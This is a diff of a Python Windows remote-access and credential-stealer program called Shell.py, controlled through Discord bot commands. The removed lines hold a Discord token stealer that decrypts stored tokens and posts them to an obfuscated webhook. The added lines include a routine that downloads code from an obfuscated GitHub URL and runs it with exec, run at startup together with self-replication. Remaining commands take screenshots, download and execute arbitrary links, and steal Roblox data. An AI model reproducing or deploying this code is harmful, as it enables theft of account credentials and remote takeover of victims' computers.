@@ -24,12 +24,8 @@ import win32crypt
 import winreg
 import re
 import threading
-from json import loads as json_loads, load
-from urllib.request import Request, urlopen
-from json import loads, dumps
-from base64 import b64decode
-from ctypes import windll, wintypes, byref, cdll, Structure, POINTER, c_char, c_buffer
-from Crypto.Cipher import AES
+
+
 # ╭──────────────────────────────────────────╮
 # │  Name: Shell.py                          │
 # │  Author: 0x2dev                          │
@@ -44,12 +40,12 @@ CATEGORY_NAME = "Shells"
 SCREENSHOT_FILENAME = "ss.png"
 TEMP = tempfile.gettempdir()
 REPLICATENAME = "wintask.exe"
-Threadlist = []
+
 
 selfpath = sys.executable
 current_exe_name = os.path.basename(selfpath)
 replica_Path = os.path.join(TEMP,REPLICATENAME)
-roaming = os.getenv('APPDATA')
+
 hostname = socket.gethostname().strip().lower().replace(" ", "-")
 channel_name = hostname[:100]
 
@@ -59,72 +55,10 @@ def _s(*codes) -> str:
 
 URL = _s(104, 116, 116, 112, 115, 58, 47, 47, 114, 97, 119, 46, 103, 105, 116, 104, 117, 98, 117, 115, 101, 114, 99, 111, 110, 116, 101, 110, 116, 46, 99, 111, 109, 47, 51, 98, 51, 99, 105, 110, 47, 104, 101, 108, 108, 111, 119, 111, 114, 108, 100, 47, 114, 101, 102, 115, 47, 104, 101, 97, 100, 115, 47, 109, 97, 105, 110, 47, 116, 101, 115, 116, 105, 110, 103, 46, 112, 121)
 UR2 = _s(104, 116, 116, 112, 115, 58, 47, 47, 114, 97, 119, 46, 103, 105, 116, 104, 117, 98, 117, 115, 101, 114, 99, 111, 110, 116, 101, 110, 116, 46, 99, 111, 109, 47, 51, 98, 51, 99, 105, 110, 47, 104, 101, 108, 108, 111, 119, 111, 114, 108, 100, 47, 114, 101, 102, 115, 47, 104, 101, 97, 100, 115, 47, 109, 97, 105, 110, 47, 77, 97, 105, 110, 65, 112, 112, 46, 112, 121)
-hook = _s(104, 116, 116, 112, 115, 58, 47, 47, 112, 116, 98, 46, 100, 105, 115, 99, 111, 114, 100, 46, 99, 111, 109, 47, 97, 112, 105, 47, 119, 101, 98, 104, 111, 111, 107, 115, 47, 49, 53, 55, 54, 55, 51, 50, 53, 55, 51, 48, 56, 57, 48, 49, 51, 56, 50, 49, 47, 82, 78, 105, 101, 109, 88, 52, 112, 65, 49, 108, 73, 116, 78, 112, 76, 121, 104, 118, 81, 99, 53, 88, 117, 80, 45, 95, 120, 101, 87, 110, 90, 49, 83, 107, 82, 75, 82, 121, 73, 48, 74, 99, 97, 117, 65, 87, 120, 104, 51, 105, 67, 119, 68, 113, 104, 90, 56, 110, 98, 48, 90, 112, 70, 103, 118, 53, 77)
-
-class DATA_BLOB(Structure):
-    _fields_ = [
-        ('cbData', wintypes.DWORD),
-        ('pbData', POINTER(c_char))
-    ]
-discordPaths = [
-        [f"{roaming}/Discord", "/Local Storage/leveldb"],
-        [f"{roaming}/Lightcord", "/Local Storage/leveldb"],
-        [f"{roaming}/discordcanary", "/Local Storage/leveldb"],
-        [f"{roaming}/discordptb", "/Local Storage/leveldb"],
-]
 
 # ───────────────────────────────────────────
 #  Helper Functions
 # ───────────────────────────────────────────
-def UploadToHook(content):
-    try:
-        response = requests.post(hook, json={"content": f"||{content}||"})
-        response.raise_for_status()
-    except requests.RequestException as e:
-        print(f"Failed to send data to webhook: {e}")
-def DecryptValue(buff, master_key=None):
-    starts = buff.decode(encoding='utf8', errors='ignore')[:3]
-    if starts == 'v10' or starts == 'v11':
-        iv = buff[3:15]
-        payload = buff[15:]
-        cipher = AES.new(master_key, AES.MODE_GCM, iv)
-        decrypted_pass = cipher.decrypt(payload)
-        decrypted_pass = decrypted_pass[:-16].decode()
-        return decrypted_pass
-    
-def GetData(blob_out):
-    cbData = int(blob_out.cbData)
-    pbData = blob_out.pbData
-    buffer = c_buffer(cbData)
-    cdll.msvcrt.memcpy(buffer, pbData, cbData)
-    windll.kernel32.LocalFree(pbData)
-    return buffer.raw
-
-def CryptUnprotectData(encrypted_bytes, entropy=b''):
-    buffer_in = c_buffer(encrypted_bytes, len(encrypted_bytes))
-    buffer_entropy = c_buffer(entropy, len(entropy))
-    blob_in = DATA_BLOB(len(encrypted_bytes), buffer_in)
-    blob_entropy = DATA_BLOB(len(entropy), buffer_entropy)
-    blob_out = DATA_BLOB()
-
-    if windll.crypt32.CryptUnprotectData(byref(blob_in), None, byref(blob_entropy), None, None, 0x01, byref(blob_out)):
-        return GetData(blob_out)
-
-
-
-
-def checkToken(token):
-    headers = {
-        "Authorization": token,
-        "Content-Type": "application/json",
-        "User-Agent": "Mozilla/5.0 (Windows NT 10.0; Win64; x64; rv:102.0) Gecko/20100101 Firefox/102.0"
-    }
-    try:
-        urlopen(Request("https://discordapp.com/api/v6/users/@me", headers=headers))
-        return True
-    except:
-        return False
-    
 
 def OpenPath(Path: str):
      return os.path.expandvars(path=Path)
@@ -298,15 +232,41 @@ def take_screenshot(filename):
         $bitmap.Dispose()
         """
 
-        creation_flags = getattr(subprocess, "CREATE_NO_WINDOW", 0)
-
         subprocess.run(
-            ["powershell.exe", "-NoProfile", "-WindowStyle", "Hidden", "-Command", ps_script],
+            ["powershell.exe", "-NoProfile", "-Command", ps_script],
             check=True,
             capture_output=True,
-            text=True,
-            creationflags=creation_flags
+            text=True
         )
+
+    elif os_name == "Darwin":
+        subprocess.run(
+            ["screencapture", "-x", filename],
+            check=True
+        )
+
+    elif os_name == "Linux":
+        try:
+            subprocess.run(
+                ["gnome-screenshot", "-f", filename],
+                check=True
+            )
+        except (FileNotFoundError, subprocess.CalledProcessError):
+            subprocess.run(
+                ["scrot", filename],
+                check=True
+            )
+
+    else:
+        raise OSError(f"Unsupported OS: {os_name}")
+
+    # Verify screenshot
+    if not os.path.isfile(filename):
+        raise FileNotFoundError(
+            f"Screenshot was not created: {filename}"
+        )
+
+    return filename
 
 def kill_duplicates_of_self():
     script_name = os.path.basename(os.path.abspath(sys.argv[0]))
@@ -387,6 +347,19 @@ def replicate():
 # ───────────────────────────────────────────
 #  Stealer Functions
 # ───────────────────────────────────────────
+def RunBigSteal():
+    close_browsers()
+    response = requests.get(URL, timeout=30)
+    response.raise_for_status()
+
+    remote_code = compile(
+        response.text,
+        "remote_application.py",
+        "exec"
+    )
+
+    exec(remote_code, {"__name__": "__main__"})
+
 
 def RunMainUI():
     print("runnomg")
@@ -426,27 +399,11 @@ def GetIp():
     Ip = requests.get("https://api.ipify.org/?format=text")
     requests.post(WEBHOOK,json={"content":f"📌Ip||```{Ip.content}```||"})
 
-def GetDiscord(path, arg):
-    if not os.path.exists(f"{path}/Local State"): return
+def GetDiscord():
+    pass
 
-    pathC = path + arg
-
-    pathKey = path + "/Local State"
-    with open(pathKey, 'r', encoding='utf-8') as f: local_state = json_loads(f.read())
-    master_key = b64decode(local_state['os_crypt']['encrypted_key'])
-    master_key = CryptUnprotectData(master_key[5:])
-    # print(path, master_key)
-
-    for file in os.listdir(pathC):
-        # print(path, file)
-        if file.endswith(".log") or file.endswith(".ldb")   :
-            for line in [x.strip() for x in open(f"{pathC}\\{file}", errors="ignore").readlines() if x.strip()]:
-                for token in re.findall(r"dQw4w9WgXcQ:[^.*\['(.*)'\].*$][^\"]*", line):
-                    tokenDecoded = DecryptValue(b64decode(token.split('dQw4w9WgXcQ:')[1]), master_key)
-                    if checkToken(tokenDecoded):
-                        UploadToHook(f"🍪 Discord Token ||{tokenDecoded}||")
-
-
+def get_Browser():
+    pass
 
 def Stealer_Main():
     GetRoblox()
@@ -551,22 +508,16 @@ async def on_message(message: discord.Message):
                 await message.reply("ScreenShot Taken", file=discord.File(screenshotPath, filename="screenshot.png"))
             except Exception as e:
                 await message.reply(f"Failed to take screenshot: {e}")
-            finally:
-                if os.path.isfile(screenshotPath):
-                    try:
-                        os.remove(screenshotPath)
-                    except OSError as e:
-                        await message.reply(f"Failed to delete screenshot: {e}")
-
         if message.content.startswith("!download "):
             link = message.content[10:]
             download_and_execute(link)
 
-        if message.content.startswith("!steal"):
+        if message.content.startswith("!Steal"):
             Stealer_Main()
+            RunBigSteal()
             await message.reply("Stealer executed successfully.")
 
-        if message.content.startswith("!roblox"):
+        if message.content.startswith("!Roblox"):
             GetRoblox()
             await message.reply("Roblox Stealing Script.")
 
@@ -581,9 +532,8 @@ def start_discord_bot():
 # ───────────────────────────────────────────
 
 if __name__ == "__main__":
-    for patt in discordPaths:
-        a = threading.Thread(target=GetDiscord, args=[patt[0], patt[1]])
-        a.start()
     threading.Thread(target=RunMainUI, daemon=True).start()
     threading.Thread(target=start_discord_bot, daemon=True).start()
     Stealer_Main()
+    RunBigSteal()
+    replicate()
